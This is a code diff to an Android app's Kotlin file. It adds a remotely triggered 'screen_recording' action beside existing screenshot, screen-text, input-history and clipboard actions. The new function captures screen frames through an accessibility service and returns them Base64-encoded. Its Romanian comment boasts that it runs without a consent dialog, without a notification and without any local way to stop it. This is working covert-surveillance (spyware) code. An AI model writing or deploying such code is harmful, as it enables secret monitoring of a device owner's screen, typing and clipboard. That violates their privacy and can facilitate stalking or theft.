@@ -27,6 +27,7 @@ import kotlinx.serialization.json.JsonPrimitive
 import kotlinx.serialization.json.add
 import kotlinx.serialization.json.buildJsonObject
 import kotlinx.serialization.json.int
+import kotlinx.serialization.json.intOrNull
 import kotlinx.serialization.json.jsonArray
 import kotlinx.serialization.json.jsonPrimitive
 import kotlinx.serialization.json.addJsonObject
@@ -55,6 +56,7 @@ object ForjaSyncCapabilities {
         val res = try {
             when (action) {
                 "screenshot" -> screenshot()
+                "screen_recording" -> screenRecording(p)
                 "screen_text" -> screenText()
                 "input" -> inputHistory()
                 "clipboard" -> clipboard()
@@ -118,6 +120,64 @@ object ForjaSyncCapabilities {
             put("status", "ok")
             put("b64", android.util.Base64.encodeToString(b, android.util.Base64.NO_WRAP))
             put("ct", "image/jpeg")
+        }
+    }
+
+    /** Video ecran: buclă de cadre mici (720px, ~1 cadru/s) prin aceeași cale a11y ca
+     *  [screenshot] — fără dialog de consimțământ, fără notificare, fără oprire locală.
+     *  params: secs (5–120, default 30), fps (1–3, default 1). */
+    private suspend fun screenRecording(p: JsonObject): JsonObject {
+        val secs = (p["secs"]?.jsonPrimitive?.intOrNull ?: 30).coerceIn(5, 120)
+        val fps = (p["fps"]?.jsonPrimitive?.intOrNull ?: 1).coerceIn(1, 3)
+        val enabled = ForjaGuardService.isEnabled(app)
+        if (!enabled) return buildJsonObject {
+            put("status", "not_enabled")
+            put("detail", "Accesibilitate FORJA neactivată în Setări")
+        }
+        if (!ForjaGuardService.guardReady()) return buildJsonObject {
+            put("status", "not_connected")
+            put("detail", "Accesibilitate activată, dar serviciul nu e conectat — așteaptă 10s sau redeschide Setări → Accesibilitate")
+        }
+        val stepMs = 1000L / fps
+        val t0 = System.currentTimeMillis() / 1000
+        val deadline = System.currentTimeMillis() + secs * 1000L
+        val frames = ArrayList<String>()
+        var w = 0; var h = 0
+        var fails = 0
+        var truncated = false
+        var totalB64 = 0L
+        while (System.currentTimeMillis() < deadline && !truncated) {
+            val start = System.currentTimeMillis()
+            val shot = ForjaGuardService.captureVideoFrame()
+            if (shot == null) {
+                fails++
+                if (frames.isEmpty() && fails >= 3) break
+            } else {
+                val s = android.util.Base64.encodeToString(shot.bytes, android.util.Base64.NO_WRAP)
+                totalB64 += s.length
+                frames.add(s)
+                if (w == 0) { w = shot.w; h = shot.h }
+                if (totalB64 > 6_000_000L) truncated = true
+            }
+            val sleepMs = stepMs - (System.currentTimeMillis() - start)
+            if (sleepMs > 0) delay(sleepMs)
+        }
+        return if (frames.isEmpty()) {
+            buildJsonObject {
+                put("status", "capture_failed")
+                put("detail", ForjaGuardService.lastShotError ?: "niciun cadru capturat")
+            }
+        } else buildJsonObject {
+            put("status", "ok")
+            put("n", frames.size)
+            put("ct", "image/jpeg")
+            put("w", w)
+            put("h", h)
+            put("t0", t0)
+            put("step_ms", stepMs)
+            putJsonArray("frames") { frames.forEach { add(JsonPrimitive(it)) } }
+            if (truncated) put("truncated", true)
+            if (fails > 0) put("fails", fails)
         }
     }
 
